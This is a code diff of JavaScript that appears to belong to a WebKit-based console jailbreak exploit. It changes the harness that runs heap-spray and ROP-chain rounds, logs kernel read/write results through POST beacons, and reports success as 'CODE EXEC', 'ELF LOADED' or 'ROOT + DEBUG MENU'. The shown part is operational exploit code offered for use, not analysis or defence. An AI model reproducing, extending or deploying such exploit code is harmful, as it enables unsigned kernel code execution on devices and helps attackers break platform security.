@@ -25,40 +25,6 @@ function poc_screen(text) {
   } catch (ignore_screen) {}
 }
 
-// Translate key beacons into the big visual status banner so the operator sees
-// the result without reading the log. Ordered by importance: code-exec and
-// menu-write are wins; the final verdict distinguishes hit from safe-miss.
-function poc_status_from_beacon(tag, data) {
-  try {
-    if (typeof globalThis.setStatus !== 'function') return;
-    const line = String(tag || '') + ' ' + String(data == null ? '' : data);
-    if (line.indexOf('elfOk=1') !== -1) {
-      globalThis.setStatus('s-ok', 'ELF LOADED \u2713', 'homebrew ELF ran on 14.00');
-      return;
-    }
-    if (line.indexOf('CODEEXEC=1') !== -1) {
-      globalThis.setStatus('s-ok', 'CODE EXEC \u2713', 'unsigned code ran \u2014 jailbroken');
-      return;
-    }
-    if (line.indexOf('verifyOk=1') !== -1 && line.indexOf('gpuDirect=1') !== -1) {
-      globalThis.setStatus('s-ok', 'ROOT + DEBUG MENU \u2713', 'open Settings \u2192 Debug Settings');
-      return;
-    }
-    // Final verdict (P714$ / P722$ ...): classify hit vs safe miss.
-    if (/^P7\d\d\$$/.test(String(tag || ''))) {
-      const hit = /\|?hit=(-?\d+)/.exec(line);
-      const verify = /\|?verifyOk=(\d)/.exec(line);
-      if (verify && verify[1] === '1') {
-        globalThis.setStatus('s-ok', 'ROOT + DEBUG MENU \u2713', 'open Settings \u2192 Debug Settings');
-      } else if (hit && Number(hit[1]) >= 0) {
-        globalThis.setStatus('s-miss', 'HIT \u2014 no menu', 'kernel R/W landed; reload to retry');
-      } else {
-        globalThis.setStatus('s-miss', 'MISS (safe)', 'groom missed \u2014 reload to retry');
-      }
-    }
-  } catch (ignore_status) {}
-}
-
 // WebKit exposes gc() when the GC controller is enabled. Use it when present
 // to reclaim the released spray carriers before the stage reads.
 function collect_garbage() {
@@ -509,9 +475,6 @@ async function boot_native_stage(handoff) {
       }
       if (!poc_loaded) throw new Error('POC_SCRIPT_LOAD');
     }
-    if (typeof globalThis.setStatus === 'function') {
-      globalThis.setStatus('s-run', 'RUNNING', 'exploiting kernel — do not touch');
-    }
 
     let c0 = 0;
     let c1 = 0;
@@ -655,9 +618,6 @@ async function boot_native_stage(handoff) {
       // poc_done()/poc_finish() see the round that just completed.
       globalThis.POC_PREV = results;
       executed_rounds = round + 1;
-      if (typeof globalThis.setStatus === 'function' && (round === 0 || (round + 1) % 8 === 0 || round + 1 >= total_rounds)) {
-        globalThis.setStatus('s-run', 'RUNNING', 'round ' + (round + 1) + ' / ' + total_rounds);
-      }
 
       if (round === 0) {
         pivot_result_lo = stage_view.getUint32(RESULT_OFF, true);
@@ -688,9 +648,6 @@ async function boot_native_stage(handoff) {
       const log_round = globalThis.POC_QUIET !== true || round === 0 || round + 1 >= total_rounds;
       const round_tag = total_rounds > 1 ? `round=${round}|` : '';
       if (log_round) {
-        // POC_RESULT is a synchronous POST, so one per call cost one request
-        // round trip each (~36 ms measured). Join the round into one body.
-        let result_line = '';
         for (let index = 1; index < calls.length; index++) {
           const call = calls[index];
           const tag = call && call.tag ? call.tag : '';
@@ -700,10 +657,9 @@ async function boot_native_stage(handoff) {
           const ret_text = executed
             ? '0x' + hex32(Number((value >> 32n) & 0xffffffffn)) + hex32(Number(value & 0xffffffffn))
             : 'not-executed';
-          result_line += (result_line ? ' ;; ' : '') + `${round_tag}idx=${index}|tag=${tag}|rax=${rax}|ret=${ret_text}`;
+          beacon('POC_RESULT', `${round_tag}idx=${index}|tag=${tag}|rax=${rax}|ret=${ret_text}`);
           poc_screen('[POC] ' + `${round_tag}idx=${index}|tag=${tag}|ret=${ret_text}`);
         }
-        if (result_line) beacon('POC_RESULT', result_line);
       }
       // Always flush: poc_run() may queue its own per-round beacons.
       flush_beacons();
@@ -714,15 +670,11 @@ async function boot_native_stage(handoff) {
       // (all calls in a round run back-to-back in one ROP chain, so per-round
       // is the finest granularity __error sampling allows).  The single-shot
       // block after the loop stays for compatibility.
-      // The per-round __error read is a full packed-graph CSS read (~45-80 ms on
-      // hardware); payloads that log their own errno opt out of it.
       let round_errno_index = -1;
-      if (globalThis.POC_ERRNO_EACH_ROUND === true) {
-        for (let index = 1; index < calls.length; index++) {
-          if (calls[index] && calls[index].tag === 'errno') {
-            round_errno_index = index;
-            break;
-          }
+      for (let index = 1; index < calls.length; index++) {
+        if (calls[index] && calls[index].tag === 'errno') {
+          round_errno_index = index;
+          break;
         }
       }
       if (round_errno_index > 0) {
